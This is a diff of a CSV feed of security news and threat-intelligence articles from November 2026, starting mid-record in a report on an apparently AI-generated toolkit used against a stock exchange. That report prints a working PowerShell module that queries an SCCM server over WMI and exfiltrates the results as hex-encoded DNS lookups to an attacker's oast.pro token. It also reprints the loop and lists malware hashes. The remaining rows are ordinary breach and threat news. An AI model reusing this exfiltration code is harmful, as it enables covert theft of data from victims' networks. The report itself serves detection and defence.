-$ErrorActionPreference = 'SilentlyContinue' try { $a = [string]((& { $j=Start-Job -ScriptBlock {try{Get-WmiObject -ComputerName '<redacted>-SCCM.<redacted>.com' -Namespace 'root\sms\site_<redacted>' -Class SMS_R_System -Filter ""LastLogonUserName='<redacted>'"" -Property Name,LastLogonUserName,ResourceId -ErrorAction Stop|ForEach-Object{'NAME='+$_.Name+';USER='+$_.LastLogonUserName+';RID='+$_.ResourceId}}catch{'WMIERR='+$_.Exception.GetBaseException().Message}} if(Wait-Job $j -Timeout 18){Receive-Job $j}else{Stop-Job $j;'WMIERR=TIMEOUT'};Remove-Job $j -Force } | Out-String).Trim()) } catch { $a = 'ERR:' + $_.Exception.Message } $b = -join ([Text.Encoding]::UTF8.GetBytes($a) | ForEach-Object { $_.ToString('x2') }) if ($b.Length -eq 0) { $b = '454d505459' } for ($i = 0; $i -lt $b.Length; $i += 50) { $n = [Math]::Min(50, $b.Length - $i) $v = $b.Substring($i, $n) try { [Net.Dns]::GetHostAddresses(""$i.$v.wmi1.danoam334iqjo0ap2scg6ofosjxfgqhsa.oast.pro"") | Out-Null } catch {} }
-
-None of these signals is conclusive on its own, but taken together they fit AI-assisted or AI-generated authorship better than they fit bespoke attacker tooling. We could not identify which model may have been used.
-
-DNS exfiltration through a testing service
-
-Each module hex-encoded its output, split it into 50 hex character chunks and resolved a DNS name for each chunk. The names were unique subdomains of a single token under oast[.]pro, a public out-of-band testing service. The output would have left the server as DNS lookups rather than as web requests, and it would have been collected by whoever controlled the token. This is the exfiltration loop as it appeared in the modules:
-
-$b = -join ([Text.Encoding]::UTF8.GetBytes($a) | ForEach-Object { $_.ToString('x2') }) if ($b.Length -eq 0) { $b = '454d505459' } for ($i = 0; $i -lt $b.Length; $i += 50) { $n = [Math]::Min(50, $b.Length - $i) $v = $b.Substring($i, $n) try { [Net.Dns]::GetHostAddresses(""$i.$v.<module>.<token>.oast[.]pro"") | Out-Null } catch {} }
-
-This is an unusual technique and may have been an additional attempt by the actors involved in this activity to stay under the radar and avoid detection.
-
-Witchetty and the attribution question
-
-Witchetty was first documented by ESET in April 2022 as one of three sub-groups of TA410, a cyberespionage operation with some links to the Cicada (aka APT10) group. In September 2022, we reported on Witchetty attacks carried out between February and September of that year against two governments in the Middle East and this same African stock exchange. In those attacks the group exploited the ProxyShell and ProxyLogon vulnerabilities in public-facing Microsoft Exchange servers to install web shells, and it used a backdoor that hid its payload in an image.
-
-Six persistence implants were present on the server in April 2026, and one of the Witchetty implants was first seen in 2020. The toolkit was different. It was modular and focused on cloud secrets and financial APIs, and it ran from a web shell under the IIS worker process, which suggests that a vulnerability may have been exploited to gain access. Web shells on public-facing servers featured in the 2022 Witchetty attacks, but the focus on cloud secrets and financial APIs differs from the Witchetty activity we have seen in earlier cases. For that reason, we treat the implants and the toolkit separately.
-
-Three explanations fit the evidence. Witchetty may have returned with new tooling. A second and more capable operator may have used the access that Witchetty established. Or an unrelated actor may have used the same compromise. We could not rule out any of them.
-
-Significance
-
-The toolkit is notable for how it was produced as much as for what it did. If the modules were generated by a model, an operator could produce 41 purpose-built scripts for one target without writing the shared plumbing by hand, and run them in a little over three minutes. The uniformity that points to AI authorship also gives defenders something to look for, since the same scaffold and exfiltration loop appeared in every module.
-
-The targets of the credential tests were the exchange's own investment API and a securities depository gateway. We found no evidence of privilege escalation or data theft, and the results of the modules went to a collector that we cannot see. Whether any credentials or keys worked, and what the attackers intended to do with them, remains unknown. However, the targeting of a financial institution like a stock exchange is in itself significant and does seem to follow with the ongoing trend of attackers focusing on financial organizations, while now also using AI to carry out these attacks.
-
-Protection
-
-For the latest protection updates, please visit the Symantec Protection Bulletin.
-
-If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
-
-Indicators of Compromise
-
-File indicators
-
-8940de2ada979ad2c53ece0b5cb84100c4df0a024b4b363e96cb6a67469e30d5 - Mimikatz
-
-5c4f6e21877dfd71e3e95254c6193457e9aab10aca7459ddaeb6d711997190de - Loader
-
-982750f4f9edd2ef51b9972a1018a8777bd9d65e0d2e43977a522bdc73ddef5f – Persistence implant that hijacks the Avast wsc_proxy component
-
-1363534d205ad60f6700d81f2af2c0ce6d959b73fd405adbb598072395bd26e5 – Persistence implant (ShellcodeLoader)
-
-0ad7e39ce6b9b7637a002c352637089f6ccf8ae39206a7d895266b21ca26ff0f – RC4-encrypted loader
-
-2e223e3c6dc7a130f0281a6c608cd58c153ec026c020c8a661b60a1e285140bf – Utility that base64-encodes beacon.bin, XORs it with 0x53 and writes Default.xml
-
-5a2f093f7ae25c5e381647549496acf375e18dd95263b921518e340ee78e5377 – DLL loader that runs only inside svchost, decrypts WindowsUpdate.xml with XOR 0x53 and maps the payload in memory
-
-b1155f47910f032217352c3a302c01de4d15cabda34331d2866f5d7a52b3ecde – Similar loader, host process svchost.exe
-
-b737eae170534f5965b90f4af807cb3f728498f3bccc9355a0afc0171e413230 – Similar loader, host process svchost.exe
-
-5fd9a352d1bec4a11134ee140aa278d07d720b45493a7f01a548293f412972ce – Similar loader, host process svchost.exe
-
-242c411cd415d55e67aae75759e5c07720fcdddc0378b5e35d4c1e4ab2b01eb8 – Similar loader, host process svchost.exe
-
-af3737ba032b8c5d3403064899ab6cc48610a397d9f67b626f99b2f0f5082202 – Similar loader, host process VSPerfCmd.exe
-
-6b3061d6e042744bb484b725031e7916b31ad224318a8c0441b9ead14ab853d5 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-9b4dadaa55479727f7c0034ff9c07165597b9a9a9376b6e564634eeaf1c6b876 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-d732660db5af253aacbc580d6114d59d233c48b3a5ead6dcfcb55246252abed2 – DLL loader that decrypts setting.dat with a repeating 16-byte XOR key and maps it in memory
-
-85e75e78a545d2fe11ac19385cc8c0789e1056a2cd4edfec32a6a6b113001e5a – Loader that decodes mfeann.log and injects it as x64 shellcode
-
-1c1704d789332c4d6ce57139d27194ac64c27bfbb1368f1006ffc3c96f3bcb80 – Nim-compiled DLL impersonating VSPMsg.dll, loader for Msg.log
-
-3ca9d65046420592e726776bb26b08719721d108f6947fd22af1d5e7cac33edc – Cobalt Strike beacon
-
-30dc80cb4c791d80eb21597232fb2f5a4111bf3dfad32c736b789d77127310ef – Cobalt Strike beacon
-
-152c125eacdacc69406b120afd95994eef0f7a0cd638c2d8723e64f79344a336 – Cobalt Strike beacon
-
-8129e103509f00f40a6a2740b76bc3f9449ac09cd9222ba289e52e86f31f616e – Cobalt Strike beacon
-
-26dc22c99e5e88363818e56dc5883258f048e426c9aa515887bf5d06872782f9 – Not available for analysis
-
-53ddb6c51aca4bd6b00ed83a8019ee1440351f8eeb95a7b6c74a2b75210d85b2 – Not available for analysis
-
-af295b5081ccdfd601a0aaecaa81fe1aa92125b548063863dbca2011cef658ce – Not available for analysis0f2c40d31887418de304ca182afb4f4fecfe95937068f11fc798778c2ca95e3f – mfeann.exe
-
-002ce0d28ec990aadbbc89df457189de37d8adaadc9c084b78eb7be9a9820c81 – vsperfcmd.exe
-
-Network IOCs
-
-danoam334iqjo0ap2scg6ofosjxfgqhsa[.]oast[.]pro"
 a0a17c830b12,a0a17c830b12,2026-11-19 10:21 UTC,"Attacks, Breaches & Threat Intel",Cato Networks,Cato Networks Blog,Identity Security Posture Management; Endpoint Security; Threat Intelligence; AI Security,Article,Threat Actors Abuse Suspected Compromised Google Ads Accounts to Target Developers with Fake Tools,https://www.catonetworks.com/blog/threat-actors-abuse-suspected-compromised-google-ads-accounts-to-target-developers-with-fake-tools/,Malwarebytes documented how attackers phish advertiser accounts and then use them to run malicious ads,"Executive summary
 
 We investigated malicious Google ads promoting fake Codex, Claude Code, and Homebrew installers. The ads appeared under identities associated with apparently legitimate businesses unrelated to the advertised tools, suggesting compromised Google Ads accounts or misuse of advertiser identities. By combining familiar software brands with routine installation steps, the lures targeted developers and technically experienced users with instructions to run unsafe commands.
@@ -22707,7 +22554,6 @@ Rakuten Securities’ woes come at the end of a bad year for Japanese companies,
 They include Burger King (11 million customers), car rental company Times Car (6.6 million), karaoke giant Daiichi Kosho (8 million), and restaurant chain Yakiniku King (11 million).
 
 In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors."
-4cca3049d084,4cca3049d084,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline,https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5,,
 66a76f09c4af,66a76f09c4af,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",ESET,ESET WeLiveSecurity,Vulnerability Management; Network Security; Endpoint Security; Identity Security Posture Management,Article,My IoT devices are no longer supported – is my smart home safe?,https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/,That means it could be at risk of attacks that exploit newly found vulnerabilities,"Security updates are vital for any software-based product. That is as true of your home PC as it is the myriad of smart devices you now use in your everyday life: from fitness trackers to smart TVs, phones and lights. If those updates are no longer produced by manufacturers because the product has been officially retired, it could spell trouble. The device usually carries on working, but every vulnerability found from then on stays open for good.
 
 In France, hackers recently targeted unsupported IoT devices which controlled the temperature of supermarket refrigerators. By exploiting bugs that were not patched because the devices had reached end of life (EoL), the hackers increased the temperature inside, spoiling food and causing potentially tens of millions of euros’ worth of damage. Many of the controllers were end-of-life models that no longer received software or security updates, and one retail group expected losses of tens of millions of euros.
@@ -22781,12 +22627,12 @@ Yes, depending on the vulnerability they exploit, it may allow them to remotely 
 Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation."
+4cca3049d084,4cca3049d084,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline,https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5,,
 bd0472713bf4,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada client documents accessed in cybersecurity breach, accounting firm says",https://news.google.com/rss/articles/CBMid0FVX3lxTE95SU9EbUdib1FPZDF0bDRyY1lBbXU4VmJ0eEgzaEk2Y25maTNQVG0yeVQydmlmcGNPREpCY1pLTWhndXRnbnQ5T2k1YnNkUWg3bjMwX25rSkRkc1NvZW9meC1Ra002ZFpPbDJqTDdhV2J4QUlCMzlv?oc=5,,
 371871fa52df,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,"KPMG Canada confirms cyber incident, unauthorized access to some clients' tax documents",https://news.google.com/rss/articles/CBMiugFBVV95cUxNdHBJTlVPV2tPVy1SX1piYW9ISU0zYk42NU9LWE14QmtRWXhScUxMWU9yc3Z2ZTMtWkl6eVZvejdoRklHdmY3MFFZNkFZWjFSaXRuWmdTMmQtZDVEblVaVzlhem1ES3E2Wm9FUno2OTRVQ1VHdDlYeGVWb2RkWnFoUlVaOFU4NkYzcjJZSUY5NHloX3dVVmNzT2h6QWtyWkxxS1laTXdBSDlybHlmVjBfaDh5YkpqNnhRbWc?oc=5,,
 049503c0966b,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMiuAFBVV95cUxPYjlLWmNQdUtIbllLUTZrUmZETllQWDIweHRNOUJwY3RqaGR6VlZkTlRBQnhsN21PQWxKQVp4RmlPTC1kdkZHb3YwSHdVZXN6Qjk0MzM1YnNmWkZhSVUxNmNnX2pYckZzWVhPN1dYOHZHQmVfWWFfV0M4cE5heG1oWndxaWplMVhuOGRyN2xKX2tialBaQ1M1ejNYSEFVVHJRMHVHVWNXaklZOWhQdTVvVmwzNG14ODJI?oc=5,,
 2b415df9f9b9,2b415df9f9b9,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,Data Security Posture Management,Article,"KPMG Canada Breach: 0 Client Counts, 1 Statement",https://news.google.com/rss/articles/CBMikgFBVV95cUxQMGRQc1RON0ZvUWR2Rm9oOFlxZzVpZVo5N05KRW85LTYxQmVfNVQ5ekVjRVBxNmF5czRrR196WkpVVXBwUWRmMjY3RWxXNGdrMFpvZ2tVTEZ4YXo0MGVuQjU2TEp4Vml1TVJUNVZkc1RZX2poQVhQYVpVNUZZdFJpZDBsQnNUZW9na2ZVWUwxd2JUdw?oc=5,,
 3d7412579f0f,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada confirms confidential client tax documents accessed in cybersecurity breach,https://news.google.com/rss/articles/CBMijgFBVV95cUxPU1Yyc1M3ZVZkWG1wQjEtZ3lXSnN6VDRZcXZoTEpBYXUyMTRNbmdJaHpQVDA3bDVzdzZDMnJCTmJqbjlaOU56TUttMUs0RnlneUl2TW9vOUxJYTdFS3FYUkxzbFZFcXE5b3MzdmhtamIzTURGT1FlcTlCckY3cTRBQWtQMzB5Z1FkV21lRUd3?oc=5,,
-609e62675b98,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Says Client Tax Records Accessed in Cybersecurity Breach,https://news.google.com/rss/articles/CBMikgFBVV95cUxNUlN3eGJPeVg4N3MwN0k0QTkzNmd1TDd2R2xneERvU0w4YTlXQWxZaUVFVmhCMnNHZGE5YnBuTU41a0VfZ3dOYmxMV2hYdXNFakFJZXR3Vl9yOE5VR0FGTTRIdTNSTEdkdm9oWnloYjJTTlRodmIzdFROYnJUbEx0NjlzekdENmw5cDgtc3k5cVdTQQ?oc=5,,
 0da99d936954,aa954e3f985a,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada hit by cybersecurity breach,https://news.google.com/rss/articles/CBMiggFBVV95cUxNWGNuWDRyQlZJejRoY0V6OHdac3JOaWNjdE9ZY0dFTnNpZVIyQWZtWGQxUnJoQUlmSnNfenRhN3JKaU1yVEl1VmFxQkRveE94S2p0cUdZUnZTNHRkWmdkSmV6QXdGam9xMnF0aFNZUzNGSlJUbmIwZXhPaXpKOUZMbVZB?oc=5,,
 d364d752172b,d364d752172b,2026-11-19 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security,Article,RMM Alerts at 2 AM: An MSP and SOC Incident Response Story,https://www.huntress.com/blog/rmm-alerts-msp-soc-incident-response,"Once Huntress confirmed the attacker still had access, TruePath locked down the client's environment again and finished the cleanup it had started after the first incident","Cybercriminals don't check the clock before they go hunting for gaps. In early September, a 2am alert in the Huntress Security Operations Center (SOC) flagged suspicious remote monitoring and management (RMM) activity. It was in the client network of a managed service provider (MSP), TruePath IT, and close to 1,000 endpoints were at risk. Twelve days later, the alert queue lit up again, indicating that the attacker still had access to the environment. These two incidents cost the client an estimated $3 million in downtime and a lot of stress.
 
@@ -23758,6 +23604,25 @@ That makes relying on static protections alone increasingly difficult. Defenders
 The tools may keep changing, but the goal for defenders remains the same: detect the attack as it develops, understand how the different stages connect, and stop it before the attacker reaches the objective.
 
 The post Same Attacks, New Speed: The Rise of Agentic Offensive Frameworks appeared first on Cato Networks."
+502240caa702,502240caa702,2026-11-18 14:00 UTC,"Attacks, Breaches & Threat Intel",SentinelOne,SentinelLabs,AI Security,Article,"LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails",https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/,"For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...","In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
+
+Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
+
+Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
+
+His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
+
+For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
+
+About the Author
+
+Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here."
 47a276032a0c,ce4423c7ffcd,2026-11-18 14:00 UTC,"Attacks, Breaches & Threat Intel",,Infosecurity Magazine,Endpoint Security; Threat Intelligence,Article,Suspected Chinese APT Rebuilds EggStreme Malware After Exposure,https://www.infosecurity-magazine.com/news/eggstreme-malware-rebuilt-after/,A suspected Chinese advanced persistent threat (APT) group rebuilt parts of the EggStreme malware framework after it was exposed by Bitdefender,"A suspected Chinese advanced persistent threat (APT) group rebuilt parts of the EggStreme malware framework after it was exposed by Bitdefender. The company said the timing suggested its report was a likely trigger.
 
 Bitdefender detailed the changes in an update to its cyberespionage research, first published in September 2025. It made no new attribution claim. It assessed with high confidence that the operation targeted multiple Philippine government organizations and with low to medium confidence that it targeted Taiwan, calling the latter a lead, not an established fact.
@@ -23787,25 +23652,6 @@ Despite the rebuild, four behaviors stayed constant: DLL sideloading (getting a 
 Bitdefender's recommendations included restricting built-in Windows tools an environment did not need, detecting DLL sideloading by library name and location, finding unmanaged machines that could still reach workstations and watching for new inbound listeners on workstations.
 
 The company argued that exposure could cost operators more than one campaign, since tooling is often shared. It said that raised a question about handing such operations to autonomous AI tools, where the chance of discovery was high, though its data did not test it."
-502240caa702,502240caa702,2026-11-18 14:00 UTC,"Attacks, Breaches & Threat Intel",SentinelOne,SentinelLabs,AI Security,Article,"LABScon26 Replay | Governing Just-in-Time Intelligence: AI, Dual-Use Capabilities, and the Limits of Guardrails",https://www.sentinelone.com/labs/labscon26-replay-governing-just-in-time-intelligence-ai-dual-use-capabilities-and-the-limits-of-guardrails/,"For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to...","In his LABScon 26 talk, Mauro Vignati, Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC), argues that guardrails cannot address the deeper problem with frontier AI. Advanced cognitive capabilities are now distributed through the same on-demand, as-a-service model that has shaped industry, and later cybercrime, for seventy years. That model was designed for industrial efficiency, not for technology this powerful.
-
-Vignati traces the model back to Toyota’s post-war just-in-time production system, built on the principle that customers get only what they need and pay only for what they get. The IT needed to coordinate that system helped give rise to application service providers and eventually to software-as-a-service. Cybercriminals later adopted the same logic for crimeware and ransomware, and hacktivists for DDoS campaigns. In each case the people taking part needed no technical skill of their own.
-
-Model-as-a-service differs from its predecessors because the capability is dual-use at the source, supplied by private technology firms largely independent of who the end users are or what they intend. Vignati explains why criminals who tried to build their own AI systems have largely turned to wrapping commercial ones instead, leaving the legitimate economy to carry the cost of training and infrastructure. He then draws on cybernetics’ law of requisite variety, the principle that any system regulating another must match its complexity, to argue that AI governance has no simple fix. In its place he proposes a layered framework for deciding what a model can do, for whom and under what conditions.
-
-His warning is that as long as the industry keeps offering powerful general-purpose models, criminals and activists will continue to parasitise commercial services.
-
-For policymakers, AI providers and threat researchers, this talk offers a historical lens on how offensive capability spreads and a starting point for thinking about how to govern it.
-
-About the Author
-
-Mauro Vignati is Advisor on Digital Technologies of Warfare at the International Committee of the Red Cross (ICRC). His work focuses on the militarisation of digital space and AI, the exploitation of the cognitive domain as a means of confrontation, and the impact of digital technologies in armed conflict on civilians, critical infrastructure and society. He has more than 20 years of experience in cybersecurity and previously spoke at LABScon 2022.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here."
 ce4423c7ffcd,ce4423c7ffcd,2026-11-18 13:55 UTC,"Attacks, Breaches & Threat Intel",Bitdefender,Bitdefender Business Insights,Endpoint Security; Threat Intelligence,Article,EggStreme Malware: Rebuilt Under Scrutiny,https://businessinsights.bitdefender.com/eggstreme-malware-revises-architecture-infrastructure,"TL;DR: After we published our first EggStreme research in September 2025, we kept monitoring this malware family, and the development we have seen since justifies an update","TL;DR: After we published our first EggStreme research in September 2025, we kept monitoring this malware family, and the development we have seen since justifies an update. Documenting advanced persistent threat (APT, a state-aligned intrusion team) operations matters because these operators depend on staying unseen: once their tooling is public, defenders can hunt for it and find intrusions before they reach their objective. After we published our research, the operators revised their malware architecture and infrastructure, and the timing suggests our report was a likely trigger.
 
 Twelve days after our report, they changed how EggStremeFuel protects its configuration. The loader’s cryptography and payload format followed 14 days later, and they appear to have moved away from the single certificate authority that once linked their servers. Based on our analysis, we assess with high confidence that the operation continues to target Philippine government organizations, with multiple victims. Based on our analysis of the samples, Taiwan is targeted as well, at low to medium confidence. The attribution is unchanged from our first report: a suspected Chinese APT group. This is a technical assessment based on the evidence available to us, not a statement about the involvement of any government.
@@ -25147,10 +24993,10 @@ Amy Ciminnisi 33:11
 Listeners, thanks for tuning in. I will put both of Chetan's blogs in the show notes below. We will have a brand new episode for you in another two weeks. In the meantime, you can check out Beers with Talos or subscribe to our Threat Source newsletter, which comes out every Thursday. And until then, stay safe out there."
 6fdbbde7182f,6fdbbde7182f,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Abuse Microsoft 365 Outage Confusion to Launch Fake Email Restoration Scams,https://news.google.com/rss/articles/CBMiVkFVX3lxTE42cFlXb1pqTmlyMnpwYjQtYkt0VjNtVkp4M1FvTjlQVUJFZVVPWE80UGtGNW5fU2dHNnFaTFZwVlpiejhRYkJvaGVLWXlLcG9yS2ppOXd30gFbQVVfeXFMTk5NcmdrRnlqMEhxMlJXbEw5TkxFRnh1cFBBamFLWGlsbGFnY1dfdTdRQ0NjZG9HMUZzRlQxNWw3ek1PdDNIWjNYRGJ4c25JbTJFME9NQWIybWw1NA?oc=5,,
 a874ad4b21c6,a874ad4b21c6,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,Email and Collaboration Security,Article,Hackers Impersonate Microsoft Exchange Online Alerts to Trick Users During Microsoft 365 Outage,https://news.google.com/rss/articles/CBMieEFVX3lxTE1sd0trNFZoblNYT1hiblgwR2FNM2NOa05PSDc2MFJBUWxYbHJVU0g2T01OczRDdVctTzFVc3c2cVdydlhyZFY2enQydDM4Q0htMkhoQjBfdEpTTmpmc3lhQm9ZNmlMd18tQ2UxOEE0RmxDYVgtTURsM9IBfkFVX3lxTFBxMHJqX1R2b0JhUDdhcGMwTTFCa3RsR05fczZkWVhlNzBsR1Y5MnNZdGhhZXk5NHdrRzRzcGl4cVAyM2dJNGxNOXdTTUtjTFJPZkFlLW41NmY3QWl0Zkk3Z1V2VTlCdG1pQWRUYXdFV0ZkSWl4LUIwM3pHc3lQZw?oc=5,,
-e3bcf888facd,e3bcf888facd,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",EY,Google News: EY,N/A,Article,How digital asset insurance can address theft and custody risks,https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5,,
-4bcc7c2342b7,4bcc7c2342b7,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Fortinet,Google News: SonicWall,Network Security,Article,Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks,https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5,,
 27f69b9a516c,27f69b9a516c,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Clients’ Tax Data Accessed Amid Spate of Hacks,https://news.google.com/rss/articles/CBMirAFBVV95cUxQcVlMTU5aUmRTQ0NxcEVQaXdUUi01V1dNNHdxbmI2c1h0aW1yTFJHc3loSk9RbFE3Nl9JcGh2MVhOR2RTelF5djVLYUtUTmJOQTg4R19HUG9JWEFpekR4VV9sT3RFSU9LNlZnaXF4UTdkc2JBenZoejh3WVJTVXlVaV9hRWdDcWdxOVd6TkxyUmF2aS1zZTdBRVZvOFBqSjVhaVBKSFZaeVQycU12?oc=5,,
 68210927b49f,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach - National,https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5,,
+4bcc7c2342b7,4bcc7c2342b7,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Fortinet,Google News: SonicWall,Network Security,Article,Hackers Abuse FortiGate and SonicWall VPN Access to Infiltrate Enterprise Networks,https://news.google.com/rss/articles/CBMiWEFVX3lxTFBUanlzVUg4dWx1Yy00UlhqdHN2SWI2MnkzaFJmS3R5X25HSGJyenZYTWx4WFY2T01ZVUk4T0lwVlUyd1BJeUdkWW1MTG9CZzFQdmUyRXpOMTbSAV5BVV95cUxNQmEwZTY1eHpUMWluQ0lBY3lERENjUEhDdktPU01UNnNEUGVUWnVlWUNYUDVjOG9TbmdKRnJHX3hKTGFtbTY2TEJQWHQwU1ZvMzFXR05kdkVVaS04dGJR?oc=5,,
+e3bcf888facd,e3bcf888facd,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",EY,Google News: EY,N/A,Article,How digital asset insurance can address theft and custody risks,https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5,,
 714f06e2952b,714f06e2952b,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Email and Collaboration Security; Identity Security Posture Management,Article,What Business Email Compromise (BEC) Looks Like & How to Catch It,https://www.huntress.com/blog/what-bec-looks-like,"6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact","If you're looking for a history lesson on your company's finances, start in your inbox, where you might find invoices and vendor details, along with the renewal haggling that shows exactly what you pay and to whom.
 
 Cybercriminals can be history buffs too. Digging through old email threads shows them exactly who to impersonate and how money actually moves. In 2025 alone, the FBI logged more than $20.8 billion in cybercrime losses, with roughly $3 billion tied to business email compromise (BEC), second only to investment fraud.
@@ -26875,95 +26721,6 @@ Microsoft said the use of specific sender domain names, such as moments-notice[.
